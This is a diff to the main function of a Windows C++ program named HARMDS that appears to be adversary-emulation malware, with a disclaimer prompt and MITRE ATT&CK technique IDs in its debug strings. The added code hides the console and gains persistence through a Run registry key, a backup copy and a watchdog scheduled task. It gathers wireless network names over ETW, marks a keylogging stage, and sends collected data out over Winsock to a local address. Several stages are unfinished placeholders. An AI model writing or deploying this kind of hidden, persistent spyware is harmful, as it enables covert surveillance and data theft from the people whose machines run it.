@@ -18,63 +18,110 @@ BOOL disclaimer() {
 }
 
 int main() {
+	////////////////////////////
+	// Setting up the program //
+	////////////////////////////
+
 	// Sets a mutex so only one instance of HARMDS can run on a system
 	HANDLE hMutex = CreateMutexW(NULL, FALSE, L"Global\\LANMAN_ETW_Tracer");
 	DWORD mutexError = GetLastError();
 
-	if (hMutex == NULL) {
-		return 1;
-	}
+	if (hMutex == NULL) {return 1;}
 	if (GetLastError() == ERROR_ALREADY_EXISTS) {
+		OutputDebugStringW(L"[KD - HARMDS] Failed to create application mutex.");
 		CloseHandle(hMutex);
 		return 0;
 	}
 
 	// Backgrounds the terminal screen so it is less visible to a user
 	FreeConsole(); 
+	OutputDebugStringW(L"[KD - HARMDS] Console is hidden from the user (T1564.003)\n");
+
+	////////////////////////
+	// Disclaimer message //
+	////////////////////////
 
 	// Shows disclaimer and user chooses to agree or not
 	BOOL result = 0;
 	std::thread disclaim([&result]{ result = disclaimer(); });
+	OutputDebugStringW(L"[KD - HARMDS] Disclaimer message is shown\n");
 	disclaim.join();
 	if (result == FALSE) {
+		OutputDebugStringW(L"[KD - HARMDS] User did not agree to run the program\n");
 		return 0;
 	}
+	OutputDebugStringW(L"[KD - HARMDS] User did agree to run the program... Begining the fun part!\n");
 
-	// Startup sequence
+	//////////////////////////////
+	// Program startup sequence //
+	//////////////////////////////
 
-	// Sets EventViewer's config
+	OutputDebugStringW(L"[KD - HARMDS] Begining persistence mechanisims\n");
 
-	// Waits till event viewer is full
+	wchar_t exeBuffer[MAX_PATH];
+	GetModuleFileNameW(nullptr, exeBuffer, MAX_PATH);
+	std::wstring primaryPath = exeBuffer;
+
+	// Adds registry keys
+	std::wstring backupPath = L"C:\\Users\\Administrator\\cmdBackup\\Harmds.exe";
+	std::wstring runKeyPath = L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run";
+
+	persistence harmds(HKEY_LOCAL_MACHINE, runKeyPath);
+	if (harmds.createKeyIfMissing()) {
+		harmds.ensurePersistence(L"Harmds", primaryPath);
+	}
+
+	OutputDebugStringW(L"[KD - HARMDS] Reg keys added (T1547.001)\n");
+
+	persistence::copyToBackup(primaryPath, L"C:\\Users\\Administrator\\cmdBackup");
+	persistence::registerWatchdogTask(primaryPath, backupPath);
+
+	OutputDebugStringW(L"[KD - HARMDS] Scheduled task created (T1053.005)\n");
+
+	// Modifies EventViewer's config
+	OutputDebugStringW(L"[KD - HARMDS] Event Log configuration is modified (T1685.001)\n");
+
+	// Waits till...
+	OutputDebugStringW(L"[KD - HARMDS] Event Log readiness condition reached\n");
 
 	// ETW time - grabs information about connected wireless networks
+	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
 	std::thread etwThread;
 	etwThread = std::thread(StartEtwSession);
 
-	// text. ToDo: Figure out the order of events
+	// Keylog Time - grabs user's keyboard input
+	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input (T?????)");
 
-	// Exfil
-	// 
-	// Winsock
+	// Send information to out
+	OutputDebugStringW(L"[KD - HARMDS] Attempting to send information via WinSock to an IP (T????)\n");
+  // Exfil with Winsock
 	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
 		return 1;
 	}
 
-	// 2. Create BufferedSender (bytes, timeout_in_ms)
+	// 1. Create BufferedSender (bytes, timeout_in_ms)
 	BufferedSender sender(64, 3000);
 	sender.StartAutoFlush(100); // Checks timeout every 100 ms, sends when timeout
 
-	// 3. Add character or string
+	// 2. Add character or string
 	sender.AddDataToSend("");
 
-	// 4. Clean up and shutdown
+	// 3. Clean up and shutdown
 	sender.StopAutoFlush();
 	sender.FlushRemaining();
 	CloseWinsockClient();
 
+	// text. 
+	OutputDebugStringW(L"[KD - HARMDS] XXX\n");
+
+	///////////////////////
+	// Shutdown sequence //
+	///////////////////////
+
 	// Shutdown sequence
-	if (etwThread.joinable()) { etwThread.join(); } // Add one of these for each thread you make if you do not call join before the shutdown sequence.
+  if (etwThread.joinable()) { etwThread.join(); } // Add one of these for each thread you make if you do not call join before the shutdown sequence.
 	StopEtwSession();
 	CloseHandle(hMutex);
+	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
 	return 0;
 }
